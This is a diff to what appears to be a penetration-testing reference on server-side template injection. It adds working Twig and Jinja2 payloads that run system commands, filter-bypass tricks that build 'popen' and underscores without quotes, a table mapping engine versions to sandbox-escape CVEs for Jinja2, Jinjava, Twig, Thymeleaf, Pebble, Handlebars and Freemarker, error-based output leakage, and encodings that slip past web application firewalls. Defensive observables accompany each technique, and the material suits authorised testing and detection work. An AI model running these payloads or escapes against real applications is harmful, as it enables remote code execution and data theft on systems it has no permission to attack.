@@ -23,7 +23,7 @@ Each technique is paired with the **defense it defeats** and the **observable it
 Twig when `system`/`exec` are blocked as direct calls:
 ```php
 {{ ['id']|filter('system') }}    {{ ['id']|map('system')|join }}
-{{ _self.env.registerUndefinedFilterCallback('system') }}{{ _self.env.getFilter('id') }}
+{{ _self.env.registerUndefinedFilterCallback('system') }}{{ _self.env.getFilter('id') }}   {# Twig <= 1.19 only #}
 ```
 
 **Observable:** `~`/`+` concatenation of short strings, `|attr`, bracket-heavy expressions, reversed strings in user fields.
@@ -44,6 +44,12 @@ Twig when `system`/`exec` are blocked as direct calls:
 {{ cycler.__init__.__globals__[request.args.a] }}      # a=os via query param (no quotes in template)
 # Jinja2 without quotes at all: use request.args / dict(...)|join
 {{ dict(po=x,pen=x)|join }}                             # -> 'popen'
+{{ request|attr(["__","class","__"]|join) }}            # underscores built by join (PayloadsAllTheThings)
+```
+```php
+{# Twig, quotes HTML-encoded (WordPress): slice letters out of dump() output of known variables, join with ~ into
+   "system" and "id", run via map; use command output (pwd) for hard characters like "/" (WPML CVE-2024-6386,
+   stealthcopter 2024-08-21) #}
 ```
 
 **Observable:** `\x5f` sequences, `['...']` indexing where dotted access is normal, values pulled from query/body params.
@@ -57,12 +63,17 @@ Twig when `system`/`exec` are blocked as direct calls:
 | Engine / sandbox | Escape |
 |---|---|
 | Jinja2 `SandboxedEnvironment` < 3.1.6 | `|attr('format')` reaches `str.format`, which can call arbitrary methods (**CVE-2025-27516**) |
-| Jinja2 < 3.1.5 | attacker controls template **content + filename** → arbitrary Python at compile (**CVE-2024-56201**) |
+| Jinja2 3.0.0 to < 3.1.5 | attacker controls template **content + filename** → arbitrary Python at compile (**CVE-2024-56201**) |
+| Jinja2 < 3.1.5 | reference to a malicious string's `.format` passed to a filter that calls it (**CVE-2024-56326**) |
 | Jinja2 (general) | `|format`/`format_map` data disclosure of restricted attributes; `str.format` gadget to walk the object graph |
-| Jinjava < 2.8.1 | sandbox bypass instantiates arbitrary Java classes → RCE (**CVE-2025-59340**) |
-| Jinjava 2.8.0–2.8.2 | sandbox bypass → arbitrary file read (**CVE-2026-25526**, fixed 2.8.3) |
-| Twig sandbox | policy bypass via allowed filters/functions reaching `system`/`map`/`filter`; Grav **CVE-2025-66294**; Mautic renders Twig unsandboxed **CVE-2026-9558** |
-| Freemarker resolver | when `Execute`/`new` are blocked, reach classes via `?api`, `ObjectConstructor`, or `TemplateClassResolver` gaps |
+| Jinjava < 2.8.1 | `constructFromCanonical()` deserializes into arbitrary classes → file/URL read, RCE chains (**CVE-2025-59340**) |
+| Jinjava < 2.7.6, 2.8.0 to < 2.8.3 | ForTag bypass → arbitrary class instantiation + file access (**CVE-2026-25526**) |
+| Twig sandbox | `sort` non-Closure callable (**CVE-2022-23614**, < 2.14.11 / 3.3.8); checks skipped (**CVE-2024-45411**, < 1.44.8 / 2.16.1 / 3.14.0); `__toString()` in arrays and ArrayAccess attributes (**CVE-2024-51754/51755**, < 3.11.2, 3.12 to < 3.14.1); Grav `cleanDangerousTwig` regex (**CVE-2025-66294**, < 1.8.0-beta.27); Mautic themes unsandboxed (**CVE-2026-9558**) |
+| Twig function filter | `{%block X%}idSEPsystem{%endblock%}` + `split` + `map` builds the callable from a block (Intigriti 2025-06-15) |
+| Thymeleaf restricted mode | 3.1.x block list only covered `java.*` (Borelenzo 2025-04-26); `new<TAB>` (**CVE-2026-40478**, <= 3.1.3); object scope (**CVE-2026-40477**); incomplete fix (**CVE-2026-41901**, < 3.1.5); expression objects (**CVE-2026-136410**, < 3.1.6) |
+| Pebble | `include` path control → file read (**CVE-2025-1686**, < 4.1.0) |
+| Handlebars | `lookupProperty` → Function constructor with `allowProtoMethodsByDefault` (**CVE-2026-106445**, < 4.7.10) |
+| Freemarker resolver | when `Execute`/`new` are blocked, reach classes via `?api`, `ObjectConstructor`, or `TemplateClassResolver` gaps (`?api`/classloader routes only < 2.3.30) |
 | Velocity | introspection via `.class.forName` chains survives many restriction configs |
 
 Workflow: fingerprint the engine **version** → map to the escape above → confirm with `id`/callback → report "patch to current".
@@ -80,6 +91,7 @@ When the engine blocks method calls but still evaluates expressions, the finding
 {{ self }}  {{ request.environ }}
 ```
 Error-based leakage: a malformed expression surfaces engine internals/config in the error page. Capture (redacted) — config read is itself high-impact.
+A verbose error page with no reflection is not a dead end: push command output into the exception message (error-based) or use a 1/0 boolean oracle (arsenal.md section 17).
 
 ---
 
@@ -94,6 +106,9 @@ Error-based leakage: a malformed expression surfaces engine internals/config in 
 %7B%7B7*7%7D%7D         &#123;&#123;7*7&#125;&#125;
 # split across parameter pollution: open in one param, close in another (if concatenated)
 # unicode homoglyph braces where the parser normalizes them
+# Freemarker square-bracket interpolation: [=7*7]
+# boolean polyglots (3*4/2) vs 3*)2(/4 carry no engine keywords and often pass signature rules
+# Go text/template syntax is rarely in WAF rule sets (Oligo 2025-05-22)
 ```
 
 **Observable:** template metacharacters in user fields, encoded brace sequences, engine syntax split across inputs.
